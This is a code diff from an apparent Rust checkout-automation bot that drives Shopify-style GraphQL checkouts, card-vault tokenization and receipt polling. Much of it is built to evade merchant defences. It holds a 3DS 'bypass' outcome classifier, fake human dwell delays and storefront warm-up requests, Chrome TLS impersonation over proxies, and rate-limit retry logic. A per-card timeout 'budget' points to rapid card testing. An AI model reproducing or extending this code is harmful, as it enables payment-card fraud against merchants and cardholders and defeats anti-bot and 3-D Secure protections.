+        // Old digital delivery Proposal: matching-conditions strategy,
+        // NONE method, no destination, stableId target, destinationChanged.
+        object.insert(
+            "delivery".to_string(),
             json!({
-                "deliveryStrategyByHandle": {
-                    "handle": ctx.delivery_handle,
-                    "customDeliveryRate": false,
-                },
-                "options": {},
+                "deliveryLines": [{
+                    "selectedDeliveryStrategy": {
+                        "deliveryStrategyMatchingConditions": {
+                            "estimatedTimeInTransit": {"any": true},
+                            "shipments": {"any": true},
+                        },
+                        "options": {},
+                    },
+                    "targetMerchandiseLines": {"lines": [{"stableId": ctx.stable_id}]},
+                    "deliveryMethodTypes": ["NONE"],
+                    "expectedTotalPrice": {"any": true},
+                    "destinationChanged": true,
+                }],
+                "noDeliveryRequired": [],
+                "useProgressiveRates": false,
+                "prefetchShippingRatesStrategy": null,
+                "supportsSplitShipping": true,
             }),
         );
-        line.insert(
-            "targetMerchandiseLines".to_string(),
-            json!({"lines": [{"stableId": ctx.stable_id}]}),
-        );
-        line.insert(
-            "expectedTotalPrice".to_string(),
-            json!({"value": {"amount": ctx.shipping_amount, "currencyCode": ctx.currency}}),
-        );
-        line.insert("destinationChanged".to_string(), json!(false));
     }
     if let Some(payment) = variables.get_mut("payment").and_then(Value::as_object_mut) {
         payment.insert(
@@ -1827,13 +2604,21 @@ pub fn ap_proposal_delivery_variables(ctx: &FlowContext) -> Value {
     variables
 }
 
-/// Additive full-query shipping Proposal body aligned with `rust-sh/ap.py`
-/// `QUERY_PROPOSAL_SHIPPING` / `_base_vars`. Existing persisted
-/// `proposal_request_body` stays unchanged.
+/// Full-query shipping Proposal body (revealed full identity/address).
 pub fn proposal_request_body_ap_shipping(ctx: &FlowContext) -> Value {
     json!({
         "query": AP_QUERY_PROPOSAL_SHIPPING,
         "variables": ap_proposal_shipping_variables(ctx),
+        "operationName": "Proposal",
+    })
+}
+
+/// Cold/minimal first shipping Proposal body (identity revealed after the
+/// first response).
+pub fn proposal_request_body_ap_shipping_cold(ctx: &FlowContext) -> Value {
+    json!({
+        "query": AP_QUERY_PROPOSAL_SHIPPING,
+        "variables": ap_proposal_shipping_variables_cold(ctx),
         "operationName": "Proposal",
     })
 }
@@ -2102,6 +2887,58 @@ pub fn submit_request_body_ap_flow(ctx: &FlowContext) -> Value {
         }
     }
     let submit_taxes = taxes_term(&ctx.tax_amount, &ctx.currency, ctx.taxes_included);
+    let submit_delivery = if ctx.requires_shipping {
+        json!({
+            "deliveryLines": [{
+                "destination": {"streetAddress": full_street_address(ctx)},
+                "selectedDeliveryStrategy": {
+                    "deliveryStrategyByHandle": {
+                        "handle": ctx.delivery_handle,
+                        "customDeliveryRate": false,
+                    },
+                    "options": {"phone": ctx.phone},
+                },
+                "targetMerchandiseLines": {
+                    "lines": [{"stableId": ctx.stable_id}]
+                },
+                "expectedTotalPrice": {
+                    "value": {
+                        "amount": ctx.shipping_amount,
+                        "currencyCode": ctx.currency,
+                    }
+                },
+                "deliveryMethodTypes": ["SHIPPING"],
+                "destinationChanged": false,
+            }],
+            "noDeliveryRequired": [],
+            "useProgressiveRates": true,
+            "prefetchShippingRatesStrategy": null,
+            "supportsSplitShipping": true,
+        })
+    } else {
+        // Old `!requiresShipping` submit delivery shape (main.go:4811-4830).
+        json!({
+            "deliveryLines": [{
+                "selectedDeliveryStrategy": {
+                    "deliveryStrategyMatchingConditions": {
+                        "estimatedTimeInTransit": {"any": true},
+                        "shipments": {"any": true},
+                    },
+                    "options": {},
+                },
+                "targetMerchandiseLines": {
+                    "lines": [{"stableId": ctx.stable_id}]
+                },
+                "deliveryMethodTypes": ["NONE"],
+                "expectedTotalPrice": {"any": true},
+                "destinationChanged": true,
+            }],
+            "noDeliveryRequired": [],
+            "useProgressiveRates": false,
+            "prefetchShippingRatesStrategy": null,
+            "supportsSplitShipping": true,
+        })
+    };
     let mut body = json!({
         "query": AP_MUTATION_SUBMIT,
         "variables": {
@@ -2109,33 +2946,7 @@ pub fn submit_request_body_ap_flow(ctx: &FlowContext) -> Value {
                 "sessionInput": {"sessionToken": ctx.session_token},
                 "queueToken": ctx.queue_token,
                 "discounts": {"lines": [], "acceptUnexpectedDiscounts": true},
-                "delivery": {
-                    "deliveryLines": [{
-                        "destination": {"streetAddress": full_street_address(ctx)},
-                        "selectedDeliveryStrategy": {
-                            "deliveryStrategyByHandle": {
-                                "handle": ctx.delivery_handle,
-                                "customDeliveryRate": false,
-                            },
-                            "options": {"phone": ctx.phone},
-                        },
-                        "targetMerchandiseLines": {
-                            "lines": [{"stableId": ctx.stable_id}]
-                        },
-                        "expectedTotalPrice": {
-                            "value": {
-                                "amount": ctx.shipping_amount,
-                                "currencyCode": ctx.currency,
-                            }
-                        },
-                        "deliveryMethodTypes": ["SHIPPING"],
-                        "destinationChanged": false,
-                    }],
-                    "noDeliveryRequired": [],
-                    "useProgressiveRates": true,
-                    "prefetchShippingRatesStrategy": null,
-                    "supportsSplitShipping": true,
-                },
+                "delivery": submit_delivery,
                 "merchandise": {"merchandiseLines": merchandise},
                 "payment": {
                     "totalAmount": {"any": true},
@@ -2161,7 +2972,9 @@ pub fn submit_request_body_ap_flow(ctx: &FlowContext) -> Value {
                     "email": ctx.email,
                     "emailChanged": false,
                     "phoneCountryCode": ctx.phone_country_code,
-                    "marketingConsent": [],
+                    "marketingConsent": [{
+                        "email": {"value": ctx.email}
+                    }],
                     "shopPayOptInPhone": {
                         "number": ctx.phone,
                         "countryCode": ctx.country_code,
@@ -2180,7 +2993,13 @@ pub fn submit_request_body_ap_flow(ctx: &FlowContext) -> Value {
             },
             "attemptToken": ctx.attempt_token,
             "metafields": [],
-            "analytics": {"requestUrl": ctx.checkout_referer()},
+            "analytics": {
+                "requestUrl": if ctx.checkout_final_url.trim().is_empty() {
+                    ctx.checkout_referer()
+                } else {
+                    ctx.checkout_final_url.clone()
+                }
+            },
         },
         "operationName": "SubmitForCompletion",
     });
@@ -2196,9 +3015,8 @@ pub fn submit_request_body_ap_flow(ctx: &FlowContext) -> Value {
     body
 }
 
-/// Sanitized PollForReceipt body (`16-*`, reqid 1891). Plain JSON, not gzipped
-/// in the capture; carries both `receiptId` and the current `sessionToken`
-/// like `main.go`/`shp.py`.
+/// Sanitized persisted PollForReceipt body (`16-*`, reqid 1891). Plain JSON,
+/// not gzipped; carries both `receiptId` and the current `sessionToken`.
 pub fn poll_request_body(ctx: &FlowContext) -> Value {
     json!({
         "variables": {
@@ -2207,6 +3025,19 @@ pub fn poll_request_body(ctx: &FlowContext) -> Value {
         },
         "operationName": "PollForReceipt",
         "id": POLL_PERSISTED_ID,
+    })
+}
+
+/// Full raw `queryPoll` body (old zip `main.go` / Go parity): plain JSON with
+/// `query`, `receiptId` + `sessionToken`, and `operationName`.
+pub fn poll_ap_request_body(ctx: &FlowContext) -> Value {
+    json!({
+        "query": AP_QUERY_POLL,
+        "variables": {
+            "receiptId": ctx.receipt_id,
+            "sessionToken": ctx.session_token,
+        },
+        "operationName": "PollForReceipt",
     })
 }
 
@@ -2287,7 +3118,12 @@ fn cart_add_fallback_headers(ctx: &FlowContext, content_type: &str) -> Result<He
         "application/json, text/javascript, */*; q=0.01",
     )?;
     set_header(&mut headers, "origin", &ctx.site_origin)?;
-    set_header(&mut headers, "referer", &format!("{}/", ctx.site))?;
+    let referer = if ctx.product_handle.trim().is_empty() {
+        format!("{}/", ctx.site)
+    } else {
+        ctx.product_url()
+    };
+    set_header(&mut headers, "referer", &referer)?;
     set_header(&mut headers, "x-requested-with", "XMLHttpRequest")?;
     set_header(&mut headers, "sec-fetch-dest", "empty")?;
     set_header(&mut headers, "sec-fetch-mode", "cors")?;
@@ -2299,6 +3135,93 @@ fn cart_add_fallback_headers(ctx: &FlowContext, content_type: &str) -> Result<He
 pub async fn cart_add_multipart(client: &Client, ctx: &FlowContext) -> Result<Response> {
     let (url, headers, body) = cart_add_request_parts(ctx)?;
     send_static_request(client, Method::POST, url, headers, Some(body)).await
+}
+
+/// Storefront warm-up is ON by default (old zip `STOREFRONT_WARMUP=true`).
+pub fn storefront_warmup_enabled() -> bool {
+    match std::env::var("STOREFRONT_WARMUP") {
+        Ok(value) => {
+            let normalized = value.trim().to_ascii_lowercase();
+            !matches!(normalized.as_str(), "0" | "false" | "no" | "off")
+        }
+        Err(_) => true,
+    }
+}
+
+/// Old-zip human pacing ranges (deterministic via `human_dwell_ms`).
+/// Before cart add: 100-300ms; cart -> checkout: 100-300ms;
+/// before PCI vault: 200-500ms; before submit: 150-400ms;
+/// before first Proposal: 150-500ms.
+pub const PRE_CART_GAP_BASE_MS: u64 = 100;
+pub const PRE_CART_GAP_SPAN_MS: u64 = 200;
+pub const PRE_CHECKOUT_GAP_BASE_MS: u64 = 100;
+pub const PRE_CHECKOUT_GAP_SPAN_MS: u64 = 200;
+pub const PRE_VAULT_GAP_BASE_MS: u64 = 200;
+pub const PRE_VAULT_GAP_SPAN_MS: u64 = 300;
+pub const PRE_SUBMIT_GAP_BASE_MS: u64 = 150;
+pub const PRE_SUBMIT_GAP_SPAN_MS: u64 = 250;
+pub const PRE_PROPOSAL_GAP_BASE_MS: u64 = 150;
+pub const PRE_PROPOSAL_GAP_SPAN_MS: u64 = 350;
+
+/// Deterministic bounded human dwell delay for warm-up / proposal gaps.
+pub fn human_dwell_ms(base_ms: u64, span_ms: u64, seed: u64) -> u64 {
+    if span_ms == 0 {
+        base_ms
+    } else {
+        base_ms.saturating_add(seed % (span_ms + 1))
+    }
+}
+
+/// Ordered storefront documents to warm the session jar: `/` then
+/// `/products/<handle>` (with the storefront root as referer).
+pub fn storefront_warmup_plan(ctx: &FlowContext) -> Vec<(String, Option<String>)> {
+    let mut plan = Vec::new();
+    let site = ctx.site.trim_end_matches('/');
+    if site.is_empty() {
+        return plan;
+    }
+    let home = format!("{}/", site);
+    plan.push((home.clone(), None));
+    let handle = ctx
+        .product_handle
+        .trim()
+        .trim_start_matches('/')
+        .to_string();
+    if !handle.is_empty() && !is_placeholder_value(&handle) {
+        plan.push((format!("{}/products/{}", site, handle), Some(home)));
+    }
+    plan
+}
+
+/// Navigation-document request parts for the storefront warm-up GETs.
+pub fn storefront_warmup_request_parts(
+    ctx: &FlowContext,
+    url: &str,
+    referer: Option<&str>,
+) -> Result<(String, HeaderMap)> {
+    let mut headers = HeaderMap::new();
+    browser_base_headers(&mut headers, ctx, &ctx.device_profile.accept_language)?;
+    set_header(
+        &mut headers,
+        "accept",
+        "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8",
+    )?;
+    set_header(
+        &mut headers,
+        "accept-language",
+        &ctx.device_profile.accept_language,
+    )?;
+    set_header(&mut headers, "upgrade-insecure-requests", "1")?;
+    set_header(&mut headers, "sec-fetch-dest", "document")?;
+    set_header(&mut headers, "sec-fetch-mode", "navigate")?;
+    set_header(&mut headers, "sec-fetch-user", "?1")?;
+    if let Some(referer) = referer {
+        set_header(&mut headers, "referer", referer)?;
+        set_header(&mut headers, "sec-fetch-site", "same-origin")?;
+    } else {
+        set_header(&mut headers, "sec-fetch-site", "none")?;
+    }
+    Ok((url.to_string(), headers))
 }
 
 fn cart_page_request_parts(ctx: &FlowContext) -> Result<(String, HeaderMap)> {
@@ -2358,6 +3281,32 @@ fn checkout_open_request_parts(ctx: &FlowContext) -> Result<(String, HeaderMap, 
 pub async fn checkout_open_post_cart(client: &Client, ctx: &FlowContext) -> Result<Response> {
     let (url, headers, body) = checkout_open_request_parts(ctx)?;
     send_static_request(client, Method::POST, url, headers, Some(body)).await
+}
+
+/// Old shopmod checkout open (`main.go:3230-3247`): nil-body POST `/checkout/`
+/// with navigation document headers. Used by the live API flow.
+fn checkout_open_old_request_parts(ctx: &FlowContext) -> Result<(String, HeaderMap, Vec<u8>)> {
+    let mut headers = HeaderMap::new();
+    browser_base_headers(&mut headers, ctx, &ctx.device_profile.accept_language)?;
+    set_header(
+        &mut headers,
+        "accept",
+        "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7",
+    )?;
+    set_header(&mut headers, "cache-control", "max-age=0")?;
+    set_header(
+        &mut headers,
+        "content-type",
+        "application/x-www-form-urlencoded",
+    )?;
+    set_header(&mut headers, "origin", &ctx.site)?;
+    set_header(&mut headers, "referer", &format!("{}/cart", ctx.site))?;
+    set_header(&mut headers, "upgrade-insecure-requests", "1")?;
+    set_header(&mut headers, "sec-fetch-dest", "document")?;
+    set_header(&mut headers, "sec-fetch-mode", "navigate")?;
+    set_header(&mut headers, "sec-fetch-site", "same-origin")?;
+    set_header(&mut headers, "sec-fetch-user", "?1")?;
+    Ok((format!("{}/checkout/", ctx.site), headers, Vec::new()))
 }
 
 fn accelerated_checkout_request_parts(ctx: &FlowContext) -> Result<(String, HeaderMap, Vec<u8>)> {
@@ -2477,6 +3426,13 @@ pub fn proposal_ap_shipping_request_parts(
     ctx: &FlowContext,
 ) -> Result<(String, HeaderMap, Vec<u8>)> {
     proposal_ap_request_parts(ctx, proposal_request_body_ap_shipping(ctx))
+}
+
+/// Plain JSON request parts for the cold/minimal first shipping Proposal.
+pub fn proposal_ap_shipping_cold_request_parts(
+    ctx: &FlowContext,
+) -> Result<(String, HeaderMap, Vec<u8>)> {
+    proposal_ap_request_parts(ctx, proposal_request_body_ap_shipping_cold(ctx))
 }
 
 /// Plain JSON (no gzip) request parts for the ap.py delivery Proposal query.
@@ -2653,11 +3609,7 @@ fn pci_sessions_request_parts_with_scope(
     ctx.device_profile.apply_generic_headers(&mut headers)?;
     set_header(&mut headers, "content-type", "application/json")?;
     set_header(&mut headers, "accept", "application/json")?;
-    set_header(
-        &mut headers,
-        "origin",
-        &format!("https://{}/", ctx.pci_host),
-    )?;
+    set_header(&mut headers, "origin", &format!("https://{}", ctx.pci_host))?;
     set_header(
         &mut headers,
         "referer",
@@ -2671,9 +3623,15 @@ fn pci_sessions_request_parts_with_scope(
         "shopify-identification-signature",
         &ctx.identification_signature,
     )?;
+    set_header(
+        &mut headers,
+        "x-checkout-cardsink-caller-identification-signature",
+        &ctx.identification_signature,
+    )?;
     set_header(&mut headers, "sec-fetch-dest", "empty")?;
     set_header(&mut headers, "sec-fetch-mode", "cors")?;
     set_header(&mut headers, "sec-fetch-site", "same-origin")?;
+    set_header(&mut headers, "sec-fetch-storage-access", "active")?;
     set_header(&mut headers, "priority", "u=1, i")?;
     Ok((
         format!("https://{}/sessions", ctx.pci_host),
@@ -2755,6 +3713,7 @@ pub async fn submit_for_completion_ap_flow(client: &Client, ctx: &FlowContext) -
     send_static_request(client, Method::POST, url, headers, Some(body)).await
 }
 
+#[allow(dead_code)]
 fn poll_request_parts(ctx: &FlowContext) -> Result<(String, HeaderMap, Vec<u8>)> {
     let body = poll_request_body(ctx);
     let headers = checkout_document_headers(ctx, false)?;
@@ -2768,10 +3727,23 @@ fn poll_request_parts(ctx: &FlowContext) -> Result<(String, HeaderMap, Vec<u8>)>
     ))
 }
 
-/// `16-poll-for-receipt.curl.txt` (reqid 1891): persisted poll, plain JSON
-/// body (no `content-encoding: gzip` observed).
+fn poll_ap_request_parts(ctx: &FlowContext) -> Result<(String, HeaderMap, Vec<u8>)> {
+    let body = poll_ap_request_body(ctx);
+    let headers = checkout_document_headers(ctx, false)?;
+    Ok((
+        format!(
+            "{}/checkouts/unstable/graphql?operationName=PollForReceipt",
+            ctx.site.trim_end_matches('/')
+        ),
+        headers,
+        json_body(&body)?,
+    ))
+}
+
+/// Full raw `PollForReceipt` query to `/checkouts/unstable/graphql`, matching
+/// old zip / Go `pollReceiptStage` (plain JSON, no gzip).
 pub async fn poll_for_receipt(client: &Client, ctx: &FlowContext) -> Result<Response> {
-    let (url, headers, body) = poll_request_parts(ctx)?;
+    let (url, headers, body) = poll_ap_request_parts(ctx)?;
     send_static_request(client, Method::POST, url, headers, Some(body)).await
 }
 
@@ -3545,6 +4517,8 @@ pub struct CapturedFields {
     pub action_type: Option<String>,
     pub action_offer_type: Option<String>,
     pub action_challenge_type: Option<String>,
+    pub action_url: Option<String>,
+    pub three_ds_bypass: bool,
     pub processing_error_code: Option<String>,
     pub poll_graphql_error_code: Option<String>,
     /// Safe error detail when PCI `/sessions` lacks a vault session `id`.
@@ -3619,6 +4593,8 @@ impl fmt::Debug for CapturedFields {
                 "action_challenge_type",
                 &redact_option(&self.action_challenge_type),
             )
+            .field("action_url", &redact_option(&self.action_url))
+            .field("three_ds_bypass", &self.three_ds_bypass)
             .field(
                 "processing_error_code",
                 &redact_option(&self.processing_error_code),
@@ -3803,7 +4779,7 @@ pub fn ap_proposal_flow_block_reason(
         .map(str::trim)
         .filter(|code| !code.is_empty())
     {
-        if classify_ap_proposal_recovery(&[code.to_string()]) == ApProposalRecoveryAction::Fail {
+        if classify_ap_proposal_recovery(&[code.to_string()]) != ApProposalRecoveryAction::None {
             return Some(code.to_string());
         }
     }
@@ -3818,7 +4794,7 @@ pub fn ap_proposal_flow_block_reason(
                 .unwrap_or_else(|| "site error: proposal unavailable".to_string()),
         );
     }
-    if is_placeholder_value(&ctx.delivery_handle) {
+    if ctx.requires_shipping && is_placeholder_value(&ctx.delivery_handle) {
         return Some(
             report
                 .last_error_code
@@ -3851,10 +4827,12 @@ pub fn classify_submit_recovery_codes(codes: &[String]) -> SubmitRecoveryAction 
     if normalized.is_empty() {
         return SubmitRecoveryAction::None;
     }
-    if normalized
-        .iter()
-        .any(|code| code == "TOOMANYREQUESTS" || code == "THROTTLED")
-    {
+    if normalized.iter().any(|code| {
+        matches!(
+            code.as_str(),
+            "TOOMANYREQUESTS" | "THROTTLED" | "TOO_MANY_REQUESTS" | "RATE_LIMITED"
+        )
+    }) {
         return SubmitRecoveryAction::RetryToken;
     }
     if normalized
@@ -3869,19 +4847,46 @@ pub fn classify_submit_recovery_codes(codes: &[String]) -> SubmitRecoveryAction 
         "PAYMENTS_PAYMENT_FLEXIBILITY_TERMS_ID_MISMATCH" => SubmitRecoveryAction::RefreshFlexId,
         "INVALID_PAYMENT_METHOD" => SubmitRecoveryAction::RefreshPaymentMethod,
         "ARTIFACT_DISSATISFACTION" => SubmitRecoveryAction::RefreshTransformerFingerprint,
-        "TAX_NEW_TAX_MUST_BE_ACCEPTED" => SubmitRecoveryAction::RefreshTaxes,
+        "TAX_NEW_TAX_MUST_BE_ACCEPTED" | "PAYMENTS_UNACCEPTABLE_PAYMENT_AMOUNT" => {
+            SubmitRecoveryAction::RefreshTaxes
+        }
         "PAYMENTS_TERMS_CHANGED"
         | "DELIVERY_STRATEGY_CONDITIONS_NOT_SATISFIED"
-        | "DELIVERY_DELIVERY_LINE_DETAIL_CHANGED" => SubmitRecoveryAction::ReproposeDelivery,
-        "PAYMENTS_CREDIT_CARD_SESSION_ID" | "MISSING_CREDIT_CARD_SESSION_INFORMATION" => {
-            SubmitRecoveryAction::RetokenizeCard
-        }
+        | "DELIVERY_DELIVERY_LINE_DETAIL_CHANGED"
+        | "DELIVERY_ADDRESS"
+        | "DELIVERY_ADDRESS_INVALID" => SubmitRecoveryAction::ReproposeDelivery,
+        "PAYMENTS_CREDIT_CARD_SESSION_ID"
+        | "MISSING_CREDIT_CARD_SESSION_INFORMATION"
+        | "VALIDATION_CUSTOM"
+        | "PAYMENT_GATEWAY_VALIDATION_ERROR" => SubmitRecoveryAction::RetokenizeCard,
         "PAYMENTS_METHOD"
         | "DELIVERY_NO_DELIVERY_STRATEGY_AVAILABLE"
         | "DELIVERY_NO_DELIVERY_STRATEGY_AVAILABLE_FOR_MERCHANDISE_LINE"
+        | "MERCHANDISE_EXPECTED_PRICE_MISMATCH"
+        | "ORDER_TOTAL_CHANGED"
         | "INVALID_SESSION_TOKEN" => SubmitRecoveryAction::RetryToken,
         _ => SubmitRecoveryAction::Fail,
     }
+}
+
+/// Wait before a submit recovery retry (pending terms pollDelay ms capped 2s,
+/// throttle pollAfter seconds/ms capped 5s, default 500ms for RetryToken).
+pub fn submit_recovery_wait_ms(action: SubmitRecoveryAction, response: &Value) -> u64 {
+    if action != SubmitRecoveryAction::RetryToken {
+        return 0;
+    }
+    if let Some(poll_delay) = find_json_u64(response, "pollDelay") {
+        return poll_delay.min(2_000);
+    }
+    if let Some(poll_after) = find_json_u64(response, "pollAfter") {
+        let millis = if poll_after > 100 {
+            poll_after
+        } else {
+            poll_after.saturating_mul(1_000)
+        };
+        return millis.min(5_000);
+    }
+    500
 }
 
 /// Extract safe machine-readable submit/negotiate error codes in response
@@ -3925,6 +4930,75 @@ pub fn extract_submit_recovery_codes(value: &Value) -> Vec<String> {
     codes
 }
 
+/// Old `SubmitRejected` message-based recovery fallbacks (localized /
+/// non-localized messages are only inspected for fixed action phrases, never
+/// copied into diagnostics).
+fn classify_submit_recovery_messages(value: &Value) -> Option<SubmitRecoveryAction> {
+    let root = value.get("data").unwrap_or(value);
+    let submit = root
+        .get("submitForCompletion")
+        .or_else(|| find_json_value(root, "submitForCompletion"));
+    let errors = submit
+        .and_then(|submit| submit.get("errors"))
+        .and_then(Value::as_array)
+        .or_else(|| {
+            root.get("errors")
+                .and_then(Value::as_array)
+                .filter(|errors| !errors.is_empty())
+        })
+        .or_else(|| {
+            value
+                .get("errors")
+                .and_then(Value::as_array)
+                .filter(|errors| !errors.is_empty())
+        })?;
+    let mut message_action = None;
+    for error in errors {
+        let mut combined = String::new();
+        for key in [
+            "code",
+            "localizedMessage",
+            "nonLocalizedMessage",
+            "message",
+            "localizedMessageHtml",
+        ] {
+            if let Some(text) = error.get(key).and_then(Value::as_str) {
+                combined.push(' ');
+                combined.push_str(text);
+            }
+        }
+        let lower = combined.to_ascii_lowercase();
+        let action = if lower.contains("missing credit card session")
+            || lower.contains("credit card session information")
+        {
+            Some(SubmitRecoveryAction::RetokenizeCard)
+        } else if lower.contains("delivery details may have changed")
+            || lower.contains("verify your shipping")
+            || lower.contains("shipping method")
+            || lower.contains("delivery_delivery_line_detail")
+            || lower.contains("delivery_line_detail")
+            || lower.contains("delivery address")
+            || lower.contains("address is invalid")
+            || lower.contains("ship to this address")
+            || lower.contains("no delivery strategy")
+            || lower.contains("no delivery available")
+        {
+            Some(SubmitRecoveryAction::ReproposeDelivery)
+        } else if lower.contains("new tax") || lower.contains("tax must be accepted") {
+            Some(SubmitRecoveryAction::RefreshTaxes)
+        } else if lower.contains("order total has changed") {
+            Some(SubmitRecoveryAction::RetryToken)
+        } else {
+            None
+        };
+        if let Some(action) = action {
+            message_action = Some(action);
+            break;
+        }
+    }
+    message_action
+}
+
 struct SubmitAttemptAnalysis {
     result_type: Option<String>,
     first_error_code: Option<String>,
@@ -3964,13 +5038,34 @@ fn analyze_submit_attempt(value: &Value) -> SubmitAttemptAnalysis {
             if first_error_code.is_none() {
                 first_error_code = Some("THROTTLED".to_string());
             }
-            retry_action = Some(SubmitRecoveryAction::RetryToken);
+            if receipt_type.is_none() {
+                retry_action = Some(SubmitRecoveryAction::RetryToken);
+            }
         }
         Some("TooManyRequests") => {
             if first_error_code.is_none() {
                 first_error_code = Some("TOOMANYREQUESTS".to_string());
             }
-            retry_action = Some(SubmitRecoveryAction::RetryToken);
+            if receipt_type.is_none() {
+                retry_action = Some(SubmitRecoveryAction::RetryToken);
+            }
+        }
+        Some("SubmitFailed") => {
+            let reason = submit
+                .and_then(|submit| submit.get("reason"))
+                .and_then(Value::as_str)
+                .unwrap_or("")
+                .to_ascii_lowercase();
+            let delivery_changed = reason.contains("delivery details may have changed")
+                || reason.contains("delivery has changed")
+                || reason.contains("delivery_delivery_line_detail")
+                || reason.contains("delivery line");
+            if delivery_changed {
+                if first_error_code.is_none() {
+                    first_error_code = Some("DELIVERY_DELIVERY_LINE_DETAIL_CHANGED".to_string());
+                }
+                retry_action = Some(SubmitRecoveryAction::RetryToken);
+            }
         }
         Some("CheckpointDenied") => {
             if first_error_code.is_none() {
@@ -3981,6 +5076,8 @@ fn analyze_submit_attempt(value: &Value) -> SubmitAttemptAnalysis {
             let action = classify_submit_recovery_codes(&error_codes);
             if action.is_retryable() {
                 retry_action = Some(action);
+            } else if let Some(message_action) = classify_submit_recovery_messages(value) {
+                retry_action = Some(message_action);
             }
         }
         None => {
@@ -4051,8 +5148,12 @@ async fn drive_submit_recovery<T: SubmitRecoveryTransport>(
         if !action.is_retryable() || attempts >= effective {
             break;
         }
+        let wait_ms = submit_recovery_wait_ms(action, &response);
         transport.apply_submit_recovery(action, &response);
         retries += 1;
+        if wait_ms > 0 {
+            tokio::time::sleep(Duration::from_millis(wait_ms)).await;
+        }
     }
 
     Ok(SubmitRecoveryReport {
@@ -4074,6 +5175,8 @@ fn extract_error_code_from_object(error: &Value) -> Option<String> {
                 .or_else(|| extensions.get("error_code"))
         })
         .or_else(|| error.get("code"))
+        .or_else(|| error.get("errorCode"))
+        .or_else(|| error.get("message").and_then(|message| message.get("code")))
         .and_then(Value::as_str)?;
     sanitize_diagnostic_code(raw)
 }
@@ -4106,8 +5209,64 @@ fn sanitize_diagnostic_typename(raw: &str) -> Option<String> {
     Some(trimmed.to_string())
 }
 
+/// PCI tokenization direct fallback decision: only when a proxy attempt was
+/// actually made and no real vault id was captured.
+pub fn should_pci_direct_fallback(proxy_attempted: bool, has_valid_vault: bool) -> bool {
+    proxy_attempted && !has_valid_vault
+}
+
+/// 3DS offsite bypass outcome (old `pollClassify3DS` parity).
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Hash)]
+pub enum ThreeDsBypassOutcome {
+    FrictionlessOk,
+    ChallengeHtml,
+    FrictionlessFail,
+    Error,
+}
+
+impl ThreeDsBypassOutcome {
+    pub fn as_str(self) -> &'static str {
+        match self {
+            ThreeDsBypassOutcome::FrictionlessOk => "FRICTIONLESS_OK",
+            ThreeDsBypassOutcome::ChallengeHtml => "CHALLENGE_HTML",
+            ThreeDsBypassOutcome::FrictionlessFail => "FRICTIONLESS_FAIL",
+            ThreeDsBypassOutcome::Error => "ERROR",
+        }
+    }
+}
+
+/// Classify an offsite challenge fetch response exactly like old `pollClassify3DS`.
+pub fn classify_3ds_bypass_response(
+    status: u16,
+    content_type: Option<&str>,
+    body: &str,
+) -> ThreeDsBypassOutcome {
+    let lower = body.to_ascii_lowercase();
+    let ctype = content_type.unwrap_or("").to_ascii_lowercase();
+    let is_html =
+        ctype.contains("text/html") || lower.contains("<html") || lower.contains("<!doctype html");
+    let is_challenge = body.contains("name=\"challengeForm\"")
+        || body.contains("id=\"challengeData\"")
+        || lower.contains("3ds-form")
+        || lower.contains("otp")
+        || (lower.contains("verification") && lower.contains("form"));
+    if (200..300).contains(&status) {
+        if is_html && is_challenge {
+            ThreeDsBypassOutcome::ChallengeHtml
+        } else {
+            ThreeDsBypassOutcome::FrictionlessOk
+        }
+    } else if (300..400).contains(&status) {
+        ThreeDsBypassOutcome::ChallengeHtml
+    } else {
+        ThreeDsBypassOutcome::FrictionlessFail
+    }
+}
+
 /// Polling budget constants; pollDelay is honored but bounded.
 pub const MAX_POLL_ATTEMPTS: usize = 8;
+pub const POLL_WALL_CLOCK_LIMIT_MS: u64 = 60_000;
+pub const POLL_INITIAL_DELAY_MS: u64 = 1_000;
 pub const MAX_POLL_DELAY_MS: u64 = 5_000;
 pub const DEFAULT_POLL_DELAY_MS: u64 = 500;
 
@@ -4564,6 +5723,7 @@ impl fmt::Display for RedactedSessionState {
 pub struct DynamicSession {
     client: Client,
     ctx: FlowContext,
+    proxy_config: Option<ProxyConfig>,
     proxy_redacted: Option<String>,
     jar: CapturedCookieJar,
     redirect_history: Vec<RedirectHop>,
@@ -4573,6 +5733,7 @@ pub struct DynamicSession {
     attempt_token_generated: bool,
     last_checkout_html: Option<String>,
     last_card: Option<CardInput>,
+    proposal_identity_revealed: bool,
 }
 
 /// Alias matching the alternate name requested by callers.
@@ -5019,20 +6180,43 @@ fn hex_digit(byte: u8) -> Option<u8> {
 }
 
 /// Chrome-on-Windows TLS/HTTP2/header emulation profile, the closest wreq
-/// equivalent to curl_cffi `impersonate="chrome"`.
+/// equivalent to curl_cffi `impersonate="chrome"` (baseline compatibility).
 pub fn chrome_emulation() -> Emulation {
+    chrome_emulation_for_profile(&DeviceProfile::baseline())
+}
+
+/// TLS/HTTP2 emulation matched to the selected coherent `DeviceProfile`.
+pub fn chrome_emulation_for_profile(profile: &DeviceProfile) -> Emulation {
+    let (wreq_profile, platform) = profile.emulation_profile();
     Emulation::builder()
-        .profile(Profile::Chrome149)
-        .platform(Platform::Windows)
+        .profile(wreq_profile)
+        .platform(platform)
         .build()
 }
 
-fn build_impersonated_client_with_config(config: Option<&ProxyConfig>) -> Result<Client> {
+/// Old zip main card client timeout (`main.go:2929`): 7s total per request,
+/// with a shorter 4s connect bound so a dead proxy cannot eat the card budget.
+pub const SESSION_CLIENT_TOTAL_TIMEOUT_SECS: u64 = 7;
+pub const SESSION_CLIENT_CONNECT_TIMEOUT_SECS: u64 = 4;
+
+/// Pure session client deadline configuration (total, connect).
+pub fn session_client_timeouts() -> (Duration, Duration) {
+    (
+        Duration::from_secs(SESSION_CLIENT_TOTAL_TIMEOUT_SECS),
+        Duration::from_secs(SESSION_CLIENT_CONNECT_TIMEOUT_SECS),
+    )
+}
+
+fn build_impersonated_client_with_config_for_profile(
+    profile: &DeviceProfile,
+    config: Option<&ProxyConfig>,
+) -> Result<Client> {
+    let (total_timeout, connect_timeout) = session_client_timeouts();
     let builder = Client::builder()
-        .emulation(chrome_emulation())
+        .emulation(chrome_emulation_for_profile(profile))
         .redirect(wreq::redirect::Policy::none())
-        .connect_timeout(Duration::from_secs(8))
-        .timeout(Duration::from_secs(35));
+        .connect_timeout(connect_timeout)
+        .timeout(total_timeout);
     if let Some(config) = config {
         let proxy = wreq::Proxy::all(config.endpoint_url()).map_err(|_| {
